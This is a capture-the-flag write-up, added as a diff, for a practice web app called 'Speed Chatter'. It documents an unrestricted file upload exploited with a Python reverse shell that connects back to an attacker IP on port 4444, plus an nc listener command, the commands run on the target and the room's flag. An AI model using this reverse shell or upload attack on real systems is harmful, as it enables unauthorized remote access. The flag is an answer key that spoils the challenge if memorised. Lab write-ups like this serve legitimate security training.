@@ -1,0 +1,55 @@
+Speed Chatting
+
+Days before Valentine's Day, TryHeartMe rushed out a new messaging platform called "Speed Chatter", promising instant connections and private conversations. But in the race to beat the holiday deadline, security took a back seat. Rumours are circulating that "Speed Chatter" was pushed to production without proper testing.
+
+As a security researcher, it's your task to break into "Speed Chatter", uncover flaws, and expose TryHeartMe's negligence before the damage becomes irreversible.
+
+Address: http://10.65.175.169:5000
+
+===================================
+
+On the "LoveConnect" Speed Chat page there is a File upload field, which after testing, accepts any file without restrictions. 
+
+This means there's a possibility of RCE via malicious file upload. The application runs on python server, the response headers:
+
+Server	Werkzeug/3.1.5 Python/3.10.12
+
+So let's try a python-targeted script upload.
+
+From https://www.revshells.com I got this script which connects to the reverse shell session on the attacker's machine.
+
+```
+import os,pty,socket;
+
+s=socket.socket();
+s.connect(("10.65.76.228",4444));
+[os.dup2(s.fileno(),f)for f in(0,1,2)];
+pty.spawn("bash")
+```
+
+Prepared the script file (shell.py), and opened an `nc` session:
+
+`nc -lvnp 4444`
+
+After uploading the file, a reverse shell is immediately opened. However, it seems like the sessions stays open for only about 3-5 seconds, so it's necessary to act quite fast. Or perhaps extend the python script to do the heavy lifting for us and just send the results.
+
+I proceeded to open the revshell a couple more times:
+
+first session:
+
+`ls`
+app.py  flag.txt  uploads
+`pwd`
+/opt/Speed_Chat
+
+second session:
+`cat flag.txt`
+THM{R3v3rs3_Sh3ll_L0v3_C0nn3ct10ns}
+
+
+
+
+
+
+
+THM{R3v3rs3_Sh3ll_L0v3_C0nn3ct10ns}
